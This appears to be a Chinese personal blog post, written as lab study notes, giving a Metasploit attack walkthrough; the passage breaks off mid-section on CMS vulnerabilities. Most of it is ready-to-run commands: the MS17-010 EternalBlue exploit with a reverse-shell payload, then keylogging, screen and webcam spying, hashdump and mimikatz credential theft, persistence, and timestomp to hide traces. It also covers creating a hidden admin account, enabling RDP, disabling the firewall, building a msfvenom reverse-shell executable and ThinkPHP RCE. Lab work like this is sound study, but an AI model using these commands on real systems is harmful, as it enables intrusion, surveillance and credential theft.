@@ -1,0 +1,689 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>MSF获取Windows的shell后 | BenD</title><meta name="author" content="Benben Dan"><meta name="copyright" content="Benben Dan"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="扫描器的使用use auxiliary&#x2F;scanner&#x2F;smb&#x2F;smb_ms17_010 攻击模块的使用下一步操作：发起攻击 (Exploit) 既然扫描器已经告诉你目标是“易受攻击”的，你现在的动作应该是从 辅助模块（Scanner） 切换到 攻击模块（Exploit）。 请按照以下顺序输入命令：  切换模块： Bash 1use exploit&#x2F;windows&#x2F;s">
+<meta property="og:type" content="article">
+<meta property="og:title" content="MSF获取Windows的shell后">
+<meta property="og:url" content="https://benbenbendang.github.io/2026/01/02/MSF%E8%8E%B7%E5%8F%96Windows%E7%9A%84shell%E5%90%8E/index.html">
+<meta property="og:site_name" content="BenD">
+<meta property="og:description" content="扫描器的使用use auxiliary&#x2F;scanner&#x2F;smb&#x2F;smb_ms17_010 攻击模块的使用下一步操作：发起攻击 (Exploit) 既然扫描器已经告诉你目标是“易受攻击”的，你现在的动作应该是从 辅助模块（Scanner） 切换到 攻击模块（Exploit）。 请按照以下顺序输入命令：  切换模块： Bash 1use exploit&#x2F;windows&#x2F;s">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://benbenbendang.github.io/img/bj/41.webp">
+<meta property="article:published_time" content="2026-01-01T19:33:48.000Z">
+<meta property="article:modified_time" content="2026-01-19T19:34:16.218Z">
+<meta property="article:author" content="Benben Dan">
+<meta property="article:tag" content="网络安全">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://benbenbendang.github.io/img/bj/41.webp"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "MSF获取Windows的shell后",
+  "url": "https://benbenbendang.github.io/2026/01/02/MSF%E8%8E%B7%E5%8F%96Windows%E7%9A%84shell%E5%90%8E/",
+  "image": "https://benbenbendang.github.io/img/bj/41.webp",
+  "datePublished": "2026-01-01T19:33:48.000Z",
+  "dateModified": "2026-01-19T19:34:16.218Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "Benben Dan",
+      "url": "https://benbenbendang.github.io"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/img/favicon.png"><link rel="canonical" href="https://benbenbendang.github.io/2026/01/02/MSF%E8%8E%B7%E5%8F%96Windows%E7%9A%84shell%E5%90%8E/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><meta name="baidu-site-verification" content="codeva-WJhT8sj3hI"/><meta name="msvalidate.01" content="F48817DE29E43EA65CF0D518491CDBD3"/><meta name="google-site-verification" content="nQegXKxlnFI0pUsI2t25lIl5bzySDG0df5AJ_bJYrjM"/><link rel="stylesheet" href="/css/index.css?v=5.5.3"><link rel="stylesheet" href="https://cdn.bootcdn.net/ajax/libs/font-awesome/6.4.2/css/all.min.css"><link rel="stylesheet" href="/css/snackbar.min.css" media="print" onload="this.media='all'"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        if (!ttl) return
+        const expiry = Date.now() + ttl * 86400000
+        localStorage.setItem(key, JSON.stringify({ value, expiry }))
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return undefined
+        const { value, expiry } = JSON.parse(itemStr)
+        if (Date.now() > expiry) {
+          localStorage.removeItem(key)
+          return undefined
+        }
+        return value
+      }
+    }
+
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => new Promise((resolve, reject) => {
+        const script = document.createElement('script')
+        script.src = url
+        script.async = true
+        Object.entries(attr).forEach(([key, val]) => script.setAttribute(key, val))
+        script.onload = script.onreadystatechange = () => {
+          if (!script.readyState || /loaded|complete/.test(script.readyState)) resolve()
+        }
+        script.onerror = reject
+        document.head.appendChild(script)
+      }),
+      getCSS: (url, id) => new Promise((resolve, reject) => {
+        const link = document.createElement('link')
+        link.rel = 'stylesheet'
+        link.href = url
+        if (id) link.id = id
+        link.onload = link.onreadystatechange = () => {
+          if (!link.readyState || /loaded|complete/.test(link.readyState)) resolve()
+        }
+        link.onerror = reject
+        document.head.appendChild(link)
+      }),
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!true && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const activateDarkMode = () => {
+        document.documentElement.setAttribute('data-theme', 'dark')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.setAttribute('data-theme', 'light')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: undefined,
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":false,"highlightMacStyle":false},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: undefined,
+  lightbox: 'null',
+  Snackbar: {"chs_to_cht":"已切换为繁体中文","cht_to_chs":"已切换为简体中文","day_to_night":"已切换为深色模式","night_to_day":"已切换为浅色模式","bgLight":"#49b1f5","bgDark":"#1f1f1f","position":"bottom-left"},
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid@4.12.0/dist/infinitegrid.min.js',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: true,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: 'MSF获取Windows的shell后',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><link rel="stylesheet" href="/css/custom.css?v=20260612-glass"><link rel="stylesheet" href="/css/custom.css?v=20260627-site-assets"><link rel="stylesheet" href="/css/APlayer.min.css"><script src="/js/APlayer.min.js"></script><meta name="generator" content="Hexo 8.1.1"></head><body><div class="bg-animation" id="web_bg" style="background-image: url(/img/1.webp);"></div><div class="post" id="body-wrap"><header class="post-bg" id="page-header" style="background-image: url(/img/bj/41.webp);"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><span class="site-name">BenD</span></a><a class="nav-page-title" href="/"><span class="site-name">MSF获取Windows的shell后</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"></div></nav><div id="post-info"><h1 class="post-title">MSF获取Windows的shell后</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-01-01T19:33:48.000Z" title="发表于 2026-01-02 03:33:48">2026-01-02</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-01-19T19:34:16.218Z" title="更新于 2026-01-20 03:34:16">2026-01-20</time></span></div><div class="meta-secondline"></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><h1 id="扫描器的使用"><a href="#扫描器的使用" class="headerlink" title="扫描器的使用"></a>扫描器的使用</h1><p>use auxiliary&#x2F;scanner&#x2F;smb&#x2F;smb_ms17_010</p>
+<h1 id="攻击模块的使用"><a href="#攻击模块的使用" class="headerlink" title="攻击模块的使用"></a>攻击模块的使用</h1><p>下一步操作：发起攻击 (Exploit)</p>
+<p>既然扫描器已经告诉你目标是“易受攻击”的，你现在的动作应该是从 <strong>辅助模块（Scanner）</strong> 切换到 <strong>攻击模块（Exploit）</strong>。</p>
+<p>请按照以下顺序输入命令：</p>
+<ol>
+<li><p><strong>切换模块</strong>：</p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">use exploit/windows/smb/ms17_010_eternalblue</span><br></pre></td></tr></table></figure>
+</li>
+<li><p><strong>设置目标 IP</strong>：</p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">set RHOSTS 192.168.20.135</span><br></pre></td></tr></table></figure>
+</li>
+<li><p><strong>设置攻击载荷（通常默认就是这个，但建议检查一下）</strong>：</p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">set PAYLOAD windows/x64/meterpreter/reverse_tcp</span><br></pre></td></tr></table></figure>
+</li>
+<li><p><strong>设置你自己的 IP（Kali 的 IP，用于接收反弹回来的 Shell）</strong>：</p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"># 先在另一个终端用 ip addr 确认你的网卡 IP</span><br><span class="line">set LHOST [你的Kali的IP]</span><br></pre></td></tr></table></figure>
+</li>
+<li><p><strong>开火攻击</strong>：</p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">exploit</span><br></pre></td></tr></table></figure></li>
+</ol>
+<h1 id="进入Windows之后的操作"><a href="#进入Windows之后的操作" class="headerlink" title="进入Windows之后的操作"></a>进入Windows之后的操作</h1><ul>
+<li><h3 id="1-基础环境与权限感知"><a href="#1-基础环境与权限感知" class="headerlink" title="1. 基础环境与权限感知"></a>1. 基础环境与权限感知</h3><p>在任何操作之前，必须先弄清楚你的身份和所处的环境。</p>
+<table>
+<thead>
+<tr>
+<th><strong>命令</strong></th>
+<th><strong>实战意义</strong></th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong><code>getuid</code></strong></td>
+<td><strong>最优先执行</strong>。查看当前用户。如果是 <code>SYSTEM</code> 则拥有最高权限，否则需考虑提权。</td>
+</tr>
+<tr>
+<td><strong><code>getsystem</code></strong></td>
+<td><strong>一键提权</strong>。利用多种内置技术尝试将权限提升至 <code>SYSTEM</code>。</td>
+</tr>
+<tr>
+<td><strong><code>sysinfo</code></strong></td>
+<td>获取目标机计算机名、OS版本、架构（x64&#x2F;x86）。这对后续选择后渗透模块至关重要。</td>
+</tr>
+<tr>
+<td><strong><code>pwd</code> &#x2F; <code>ls</code></strong></td>
+<td>查看当前所在的目录及其文件，寻找有价值的文档或配置文件。”C:\Users\Sun\Desktop”</td>
+</tr>
+</tbody></table>
+<hr>
+<h3 id="2-秘密侦察与监控"><a href="#2-秘密侦察与监控" class="headerlink" title="2. 秘密侦察与监控"></a>2. 秘密侦察与监控</h3><p>这些命令用于获取目标用户的实时行为，且不容易被发觉。</p>
+<table>
+<thead>
+<tr>
+<th><strong>命令</strong></th>
+<th><strong>实战意义</strong></th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong><code>ps</code></strong></td>
+<td>查看进程列表。重点寻找：1. <strong>杀软进程</strong>（避开监控）；2. <strong>用户常用进程</strong>（如浏览器、办公软件）。</td>
+</tr>
+<tr>
+<td><strong><code>screenshot</code></strong></td>
+<td><strong>实战大杀器</strong>。截取目标当前的屏幕。可以直接看到用户在做什么，甚至看到他在输密码。</td>
+</tr>
+<tr>
+<td><strong><code>keyscan_start</code></strong></td>
+<td>开启<strong>键盘记录</strong>。记录用户在键盘上输入的所有内容（包括登录网页的账号密码）。</td>
+</tr>
+<tr>
+<td><strong><code>keyscan_dump</code></strong></td>
+<td>导出并查看记录到的键盘内容。</td>
+</tr>
+<tr>
+<td><strong><code>webcam_stream</code></strong></td>
+<td>开启摄像头实时监控（如果对方有摄像头）。</td>
+</tr>
+</tbody></table>
+<hr>
+<h3 id="3-凭据窃取（拿密码）"><a href="#3-凭据窃取（拿密码）" class="headerlink" title="3. 凭据窃取（拿密码）"></a>3. 凭据窃取（拿密码）</h3><p>渗透的终极目标之一就是拿走密码，用于横向移动。</p>
+<table>
+<thead>
+<tr>
+<th><strong>命令</strong></th>
+<th><strong>实战意义</strong></th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong><code>hashdump</code></strong></td>
+<td>导出本地 SAM 数据库中的用户密码 Hash（NTLM）。拿到后可在 Kali 中用 <code>John the Ripper</code> 破解。</td>
+</tr>
+<tr>
+<td><strong><code>load kiwi</code></strong></td>
+<td>加载 <strong>Mimikatz</strong> 插件。</td>
+</tr>
+<tr>
+<td><strong><code>creds_all</code></strong></td>
+<td>在加载 kiwi 后使用，尝试从内存中直接抓取<strong>明文密码</strong>。</td>
+</tr>
+</tbody></table>
+<hr>
+<h3 id="4-权限维持与隐藏"><a href="#4-权限维持与隐藏" class="headerlink" title="4. 权限维持与隐藏"></a>4. 权限维持与隐藏</h3><p>防止因为对方重启或网络波动导致 Shell 丢失。</p>
+<table>
+<thead>
+<tr>
+<th><strong>命令</strong></th>
+<th><strong>实战意义</strong></th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong><code>migrate [PID]</code></strong></td>
+<td><strong>进场必做</strong>。将当前 Shell 注入到稳定的系统进程（如 <code>explorer.exe</code> 或 <code>services.exe</code>）。防止原漏洞程序关闭导致连接中断。使用ps查看有用的进程</td>
+</tr>
+<tr>
+<td><strong><code>run persistence</code></strong></td>
+<td>自动化脚本。在目标机写注册表或启动项，实现永久控制（慎用，留痕较多）。</td>
+</tr>
+<tr>
+<td><strong><code>timestomp</code></strong></td>
+<td>修改文件的“创建、修改、访问”时间。用于<strong>清理痕迹</strong>，让管理员无法通过时间排序找到你上传的后门文件。</td>
+</tr>
+</tbody></table>
+<hr>
+<h3 id="5-系统交互与内网渗透"><a href="#5-系统交互与内网渗透" class="headerlink" title="5. 系统交互与内网渗透"></a>5. 系统交互与内网渗透</h3><p>当你需要更深度的操作时。</p>
+<table>
+<thead>
+<tr>
+<th><strong>命令</strong></th>
+<th><strong>实战意义</strong></th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong><code>shell</code></strong></td>
+<td>进入目标系统的标准命令行（CMD 或 PowerShell）。执行原生系统命令。</td>
+</tr>
+<tr>
+<td><strong><code>upload / download</code></strong></td>
+<td>上传木马、脚本或下载目标的敏感资料、数据库文件。</td>
+</tr>
+<tr>
+<td><strong><code>portfwd</code></strong></td>
+<td><strong>内网穿透核心</strong>。将目标内网中其他机器的端口转发到本地。例如：将内网某数据库的 3306 转发到你的 Kali。</td>
+</tr>
+</tbody></table>
+</li>
+</ul>
+<h3 id="1-核心操作：新建用户并授权"><a href="#1-核心操作：新建用户并授权" class="headerlink" title="1. 核心操作：新建用户并授权"></a>1. 核心操作：新建用户并授权</h3><p>在 <code>meterpreter &gt;</code> 提示符下输入 <code>shell</code> 进入 Windows 的 CMD 模式：</p>
+<p>DOS</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">C:\Windows\system32&gt; net user guest123 Password@123 /add</span><br><span class="line">C:\Windows\system32&gt; net localgroup administrators guest123 /add</span><br></pre></td></tr></table></figure>
+
+<ul>
+<li><strong>注意</strong>：如果显示“命令成功完成”，说明账号已创建。如果提示“密码不满足要求”，请尝试更复杂的密码，如 <code>Admin#123.com</code>。</li>
+</ul>
+<h3 id="2-开启远程桌面（3389-端口）"><a href="#2-开启远程桌面（3389-端口）" class="headerlink" title="2. 开启远程桌面（3389 端口）"></a>2. 开启远程桌面（3389 端口）</h3><p>MS17-010 拿到的 Shell 通常可以直接修改注册表来打开 RDP：</p>
+<p>DOS</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"># 1. 开启远程桌面功能</span><br><span class="line">REG ADD &quot;HKLM\System\CurrentControlSet\Control\Terminal Server&quot; /v fDenyTSConnections /t REG_DWORD /d 0 /f</span><br><span class="line"></span><br><span class="line"># 2. 修改允许任何版本的 RDP 连接（防止因加密等级不同连不上）</span><br><span class="line">REG ADD &quot;HKLM\System\CurrentControlSet\Control\Terminal Server\WinStations\RDP-Tcp&quot; /v UserAuthentication /t REG_DWORD /d 0 /f</span><br></pre></td></tr></table></figure>
+
+<h3 id="3-在-Kali-上进行登录连接"><a href="#3-在-Kali-上进行登录连接" class="headerlink" title="3. 在 Kali 上进行登录连接"></a>3. 在 Kali 上进行登录连接</h3><p>不要关闭 MSF 会话，新开一个终端，使用 <code>xfreerdp</code> 连接目标：</p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">xfreerdp /u:guest123 /p:Password@123 /v:192.168.20.135 /dynamic-resolution</span><br></pre></td></tr></table></figure>
+
+<ul>
+<li><p><strong>如果连接被拒绝</strong>：可能是防火墙（Firewall）挡住了。</p>
+</li>
+<li><p><strong>解决方法</strong>（在 Shell 中输入）：</p>
+<p>DOS</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">netsh advfirewall set allprofiles state off</span><br></pre></td></tr></table></figure></li>
+</ul>
+<hr>
+<h3 id="MSF-的“一键懒人”命令"><a href="#MSF-的“一键懒人”命令" class="headerlink" title="MSF 的“一键懒人”命令"></a>MSF 的“一键懒人”命令</h3><p>既然你在用 MSF，其实有一个比手动敲 <code>net user</code> 更简单的方法。直接在 <strong>Meterpreter</strong> 提示符下执行：</p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">meterpreter &gt; run getgui -u hacker -p Hacker@123</span><br></pre></td></tr></table></figure>
+
+<ul>
+<li><strong>这个脚本会自动帮你：</strong><ol>
+<li>创建用户 <code>hacker</code>。</li>
+<li>将其加入管理员组。</li>
+<li>修改注册表开启 3389 端口。</li>
+<li>自动处理防火墙策略。</li>
+</ol>
+</li>
+</ul>
+<h1 id="反弹shell生成"><a href="#反弹shell生成" class="headerlink" title="反弹shell生成"></a>反弹shell生成</h1><p><strong>第一步：重新生成木马（以 64 位 Meterpreter 为例）</strong></p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.20.137 LPORT=6666 -f exe &gt; shell.exe</span><br></pre></td></tr></table></figure>
+
+<p><strong>第二步：精准配置监听器</strong></p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">use exploit/multi/handler</span><br><span class="line"># 必须与上面 -p 参数完全一致！</span><br><span class="line">set PAYLOAD windows/x64/meterpreter/reverse_tcp </span><br><span class="line">set LHOST 192.168.20.137</span><br><span class="line">set LPORT 6666</span><br><span class="line"># 建议开启这个，防止一个 Session 挂了导致整个监听器停止</span><br><span class="line">set ExitOnSession false </span><br><span class="line">run</span><br></pre></td></tr></table></figure>
+
+<p><strong>第三步：在目标机（Windows 7）运行 <code>shell.exe</code></strong> 一旦运行，你的 Kali 就会瞬间弹回一个 <code>meterpreter &gt;</code> 提示符。</p>
+<h1 id="web模块的使用方法"><a href="#web模块的使用方法" class="headerlink" title="web模块的使用方法"></a>web模块的使用方法</h1><h3 id="1-第一步：指纹识别与目录探测"><a href="#1-第一步：指纹识别与目录探测" class="headerlink" title="1. 第一步：指纹识别与目录探测"></a>1. 第一步：指纹识别与目录探测</h3><p>在攻击之前，必须先了解对方网页使用的是什么技术架构（如 PHP, Apache, CMS 等）。</p>
+<ul>
+<li><p><strong>识别 Web 服务指纹</strong>：</p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">use auxiliary/scanner/http/http_version</span><br><span class="line">set RHOSTS [靶机IP]</span><br><span class="line">run</span><br></pre></td></tr></table></figure>
+</li>
+<li><p><strong>敏感目录扫描</strong>（类似 <code>dirb</code> 的功能）：</p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">use auxiliary/scanner/http/dir_scanner</span><br><span class="line">set RHOSTS [靶机IP]</span><br><span class="line">run</span><br></pre></td></tr></table></figure></li>
+</ul>
+<hr>
+<h3 id="2-第二步：使用-WMAP-进行全自动化-Web-扫描"><a href="#2-第二步：使用-WMAP-进行全自动化-Web-扫描" class="headerlink" title="2. 第二步：使用 WMAP 进行全自动化 Web 扫描"></a>2. 第二步：使用 WMAP 进行全自动化 Web 扫描</h3><p><strong>WMAP</strong> 是 MSF 中专门用于 Web 扫描的插件，它集成了大量的 HTTP 辅助模块，可以自动扫描 SQL 注入、文件包含、目录遍历等漏洞。</p>
+<h4 id="操作流程："><a href="#操作流程：" class="headerlink" title="操作流程："></a><strong>操作流程：</strong></h4><ol>
+<li><p><strong>加载 WMAP 插件</strong>：</p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">load wmap</span><br></pre></td></tr></table></figure>
+</li>
+<li><p><strong>添加目标站点</strong>：</p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">wmap_sites -a http://[靶机IP]:[端口]</span><br></pre></td></tr></table></figure>
+</li>
+<li><p><strong>定义扫描目标</strong>：</p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">wmap_targets -t http://[靶机IP]:[端口]/index.php</span><br></pre></td></tr></table></figure>
+</li>
+<li><p><strong>列出并运行所有匹配的扫描模块</strong>：</p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">wmap_run -t  # 检查哪些模块可用</span><br><span class="line">wmap_run -e  # 正式开始全量扫描</span><br></pre></td></tr></table></figure>
+</li>
+<li><p><strong>查看结果</strong>：</p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">wmap_vulns -l</span><br></pre></td></tr></table></figure></li>
+</ol>
+<hr>
+<h3 id="3-第三步：针对性扫描常见-Web-漏洞"><a href="#3-第三步：针对性扫描常见-Web-漏洞" class="headerlink" title="3. 第三步：针对性扫描常见 Web 漏洞"></a>3. 第三步：针对性扫描常见 Web 漏洞</h3><p>如果你通过指纹识别发现了一些端倪，可以使用特定的扫描模块进行“点对点”探测。</p>
+<table>
+<thead>
+<tr>
+<th><strong>漏洞类型</strong></th>
+<th><strong>常用 MSF 扫描模块路径</strong></th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>SQL 注入</strong></td>
+<td><code>auxiliary/scanner/http/sql_injection</code></td>
+</tr>
+<tr>
+<td><strong>通用目录遍历</strong></td>
+<td><code>auxiliary/scanner/http/http_traversal</code></td>
+</tr>
+<tr>
+<td><strong>敏感备份文件</strong></td>
+<td><code>auxiliary/scanner/http/backup_file</code></td>
+</tr>
+<tr>
+<td><strong>Struts2 漏洞</strong></td>
+<td><code>auxiliary/scanner/http/struts_scanner_ognl</code></td>
+</tr>
+<tr>
+<td><strong>文件包含 (LFI)</strong></td>
+<td><code>auxiliary/scanner/http/lfi_dotdot_slash</code></td>
+</tr>
+</tbody></table>
+<h1 id="使用-MSF-专用模块扫描"><a href="#使用-MSF-专用模块扫描" class="headerlink" title="使用 MSF 专用模块扫描"></a>使用 MSF 专用模块扫描</h1><p>既然你在学习 MSF，这是最推荐的方法。MSF 内置了多个针对 ThinkPHP 5 的扫描和利用模块。</p>
+<ol>
+<li><p><strong>搜索相关模块</strong>：</p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">msf6 &gt; search thinkphp</span><br></pre></td></tr></table></figure>
+</li>
+<li><p><strong>选择扫描&#x2F;利用模块</strong>（推荐使用 <code>rce</code> 模块）：</p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">msf6 &gt; use exploit/unix/webapp/thinkphp_rce</span><br></pre></td></tr></table></figure>
+</li>
+<li><p><strong>配置参数</strong>：</p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">msf6 &gt; set RHOSTS [靶机IP]</span><br><span class="line">msf6 &gt; set RPORT [端口]</span><br><span class="line">msf6 &gt; set TARGETURI /  # 如果是在public目录下，可能需要设为 /public/</span><br></pre></td></tr></table></figure>
+</li>
+<li><p><strong>检查漏洞是否存在（不直接攻击）</strong>：</p>
+<p>Bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">msf6 &gt; check</span><br></pre></td></tr></table></figure>
+
+<p><em>如果显示 <code>The target is vulnerable</code>，说明稳了！</em></p>
+</li>
+</ol>
+<h1 id="靶场"><a href="#靶场" class="headerlink" title="靶场"></a>靶场</h1><p>flag{&amp;LRDX@sU}</p>
+<h1 id="CMS"><a href="#CMS" class="headerlink" title="CMS"></a>CMS</h1><p><strong>CMS</strong> 全称是 <strong>Content Management System</strong>（内容管理系统）。</p>
+<p>在没有 CMS 的年代，改一个网页的标题都需要程序员去修改 HTML 代码。有了 CMS 后，你就像用 Word 文档一样，在后台打字、传图片，点击“发布”，网页就自动生成了。</p>
+<ul>
+<li><strong>核心组件</strong>：<ul>
+<li><strong>后台界面</strong>：管理员登录后发文章、改配置的地方。</li>
+<li><strong>数据库</strong>：存储所有文字内容、用户信息。</li>
+<li><strong>模板&#x2F;主题</strong>：决定网站的外观。</li>
+</ul>
+</li>
+<li><strong>常见的 CMS</strong>：<ul>
+<li><strong>个人&#x2F;博客</strong>：WordPress (全球市场份额第一)。</li>
+<li><strong>企业&#x2F;门户</strong>：DedeCMS (织梦)、帝国 CMS、PHPCMS。</li>
+<li><strong>论坛</strong>：Discuz!。</li>
+<li><strong>电商</strong>：Magento、ECShop。</li>
+</ul>
+</li>
+</ul>
+<hr>
+<h3 id="2-什么是-CMS-漏洞？"><a href="#2-什么是-CMS-漏洞？" class="headerlink" title="2. 什么是 CMS 漏洞？"></a>2. 什么是 CMS 漏洞？</h3><p>由于 CMS 是通用的开源软件，全世界都在用同一套代码。一旦某行代码被发现存在安全缺陷，所有使用该版本 CMS 的网站都会瞬间变成“活靶子”。</p>
+<p><strong>常见的 CMS 漏洞类型包括：</strong></p>
+<ol>
+<li><strong>代码执行 (RCE)</strong>：像你刚才玩的 ThinkPHP 漏洞一样，攻击者可以直接发送指令让服务器执行，从而拿到 Shell。</li>
+<li><strong>SQL 注入</strong>：通过在文章搜索框、留言板输入恶意语句，把数据库里的管理员账号密码“骗”出来。</li>
+<li><strong>文件上传漏洞</strong>：CMS 允许用户传头像，但如果过滤不严，攻击者可以直接传一个 PHP 木马（WebShell）。</li>
+<li><strong>越权&#x2F;弱口令</strong>：很多 CMS 安装后默认密码是 <code>admin/admin888</code>，或者可以通过特定路径绕过登录。</li>
+</ol>
+<hr>
+<h3 id="3-著名的-CMS-漏洞（渗透必知）"><a href="#3-著名的-CMS-漏洞（渗透必知）" class="headerlink" title="3. 著名的 CMS 漏洞（渗透必知）"></a>3. 著名的 CMS 漏洞（渗透必知）</h3><p>在网络安全历史上，以下几个 CMS 漏洞非常出名，也是靶场和实战中经常遇到的：</p>
